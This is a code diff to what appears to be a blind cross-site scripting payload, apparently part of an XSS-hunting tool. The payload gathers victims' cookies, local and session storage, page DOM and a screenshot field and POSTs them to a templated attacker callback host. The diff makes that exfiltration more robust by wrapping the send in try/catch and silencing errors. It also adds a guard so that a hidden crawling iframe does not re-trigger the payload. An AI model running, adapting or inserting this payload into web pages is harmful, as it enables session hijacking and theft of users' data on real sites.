@@ -15,28 +15,28 @@ function ez_cb(e, t, o) {
     var d = {}, dk;
     for (dk in e) if (e.hasOwnProperty(dk)) d[dk] = e[dk];
     var s, n = "{{protocol}}://{{domain}}/callback";
-    (s = window.XMLHttpRequest ? new XMLHttpRequest : new ActiveXObject("Microsoft.XMLHTTP")).open("POST", n, !0);
-    s.setRequestHeader("Content-type", "text/plain");
-    s.onreadystatechange = function () {
-        if (4 === s.readyState) {
-            if (200 === s.status) {
-                null !== t && t(s.responseText);
-            } else {
-                if (0 === s.status) {
-                    "function" == typeof ez_bc && ez_bc(d);
-                }
-                if (0 === o) {
-                    d.cookies = "";
-                    d.localstorage = "";
-                    d.sessionstorage = "";
-                    d.dom = "Error callback: " + s.status;
-                    d.screenshot = "";
-                    ez_cb(d, t, 1);
+    try {
+        (s = window.XMLHttpRequest ? new XMLHttpRequest : new ActiveXObject("Microsoft.XMLHTTP")).open("POST", n, !0);
+        s.setRequestHeader("Content-type", "text/plain");
+        s.onreadystatechange = function () {
+            if (4 === s.readyState) {
+                if (200 === s.status) {
+                    null !== t && t(s.responseText);
+                } else {
+                    if (0 === s.status) {
+                        "function" == typeof ez_bc && ez_bc(d);
+                    }
+                    if (0 === o) {
+                        d.cookies = "";
+                        d.localstorage = "";
+                        d.sessionstorage = "";
+                        d.dom = "Error callback: " + s.status;
+                        d.screenshot = "";
+                        ez_cb(d, t, 1);
+                    }
                 }
             }
-        }
-    };
-    try {
+        };
         s.send(ez_se(d));
     } catch (n) {
         "function" == typeof ez_bc && ez_bc(d);
@@ -186,7 +186,7 @@ function ez_hL() {
             ez_once = !0;
             ez_s();
             ez_nW();
-            ez_fin();
+            try { ez_fin(); } catch (e) { }
             ez_cp();
             ez_p();
         };
@@ -212,6 +212,7 @@ function ez_cp() {
 }
 
 function ez_as() {
+    try { if ("ezsp" === window.name) return; } catch (e) { }
     var sm = "/*ez:spider*/";
     if ("0" !== sm) {
         var t = document.getElementsByTagName("a"), e = {};
@@ -226,6 +227,7 @@ function ez_as() {
         } else if ("2" === sm) {
             var i = document.createElement("iframe");
             i.style.display = "none";
+            i.name = "ezsp";
             try {
                 document.body.appendChild(i);
             } catch (t) {
